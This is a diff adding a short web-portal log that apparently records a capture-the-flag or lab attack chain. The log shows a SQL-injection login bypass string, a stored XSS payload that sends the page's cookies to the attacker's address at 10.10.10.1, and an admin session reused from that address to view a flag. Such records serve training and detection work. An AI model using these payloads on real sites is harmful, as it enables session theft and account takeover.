@@ -1,0 +1,6 @@
+2026-11-30T10:00:03+00:00 meridian-dmz meridian-portal: event=auth outcome=bypass user="agent01' -- " src=10.10.10.1 path=/login
+2026-11-30T10:01:15+00:00 meridian-dmz meridian-portal: event=auth outcome=success user=agent01 src=10.10.10.1 path=/portal
+2026-11-30T10:02:47+00:00 meridian-dmz meridian-portal: event=note_create shipment=MRD-48213 author=agent01 xss=1 src=10.10.10.1 body="<script>new Image().src='http://10.10.10.1:8000/?c='+document.cookie</script>"
+2026-11-30T10:03:12+00:00 meridian-dmz meridian-portal: event=admin_access user=s.whitfield src=10.10.10.30 ua=HeadlessChrome/120
+2026-11-30T10:05:12+00:00 meridian-dmz meridian-portal: event=admin_access user=s.whitfield src=10.10.10.1 ua=python-requests/2.31
+2026-11-30T10:05:40+00:00 meridian-dmz meridian-portal: event=flag_view user=s.whitfield src=10.10.10.1 path=/admin/dashboard
